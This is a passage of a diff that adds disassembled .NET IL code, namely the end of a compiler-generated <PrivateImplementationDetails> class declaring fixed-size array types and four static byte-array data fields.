+		.pack 1
+		.size 6
+
+	} // end of class __StaticArrayInitTypeSize=6
+
+	.class nested assembly explicit ansi sealed '__StaticArrayInitTypeSize=16'
+		extends [System.Runtime]System.ValueType
+	{
+		.pack 1
+		.size 16
+
+	} // end of class __StaticArrayInitTypeSize=16
+
+	.class nested assembly explicit ansi sealed '__StaticArrayInitTypeSize=35'
+		extends [System.Runtime]System.ValueType
+	{
+		.pack 1
+		.size 35
+
+	} // end of class __StaticArrayInitTypeSize=35
+
+
+	// Fields
+	.field assembly static initonly valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=6' '5EDE9174F8E29A7B973109E111AFB3640980386C2CEFF0F7896E062A8499E6E3' at I_00003B18
+	.data cil I_00003B18 = bytearray (
+		07 04 08 02 08 02
+	)
+	.field assembly static initonly valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=35' A930F06C2884767C13C9A67D8C9D6420155B86B1F420FD1E55B3CF38B5A589CA at I_00003B20
+	.data cil I_00003B20 = bytearray (
+		02 15 07 72 77 74 3a 07 2d 01 26 1e 04 2f 22 33
+		18 31 35 04 25 1e 36 70 35 29 1e 25 33 71 31 31
+		24 13 3c
+	)
+	.field assembly static initonly valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=16' AF74CD88ABE1462BCDBC7236D40C3500216C70E92119AF9A31C6222DB10434EE at I_00003B48
+	.data cil I_00003B48 = bytearray (
+		37 67 00 40 e0 ce f0 32 82 41 01 4e 4f 59 06 ec
+	)
+	.field assembly static initonly valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=16' D613F8A1806C1CED532FE2A74C4063F7D1D60C805711D57984C1DC9236A400DE at I_00003B58
+	.data cil I_00003B58 = bytearray (
+		07 88 4b 9b d3 57 c3 b8 9c ed 5c 31 5b 52 be 74
+	)
+
+} // end of class <PrivateImplementationDetails>
+
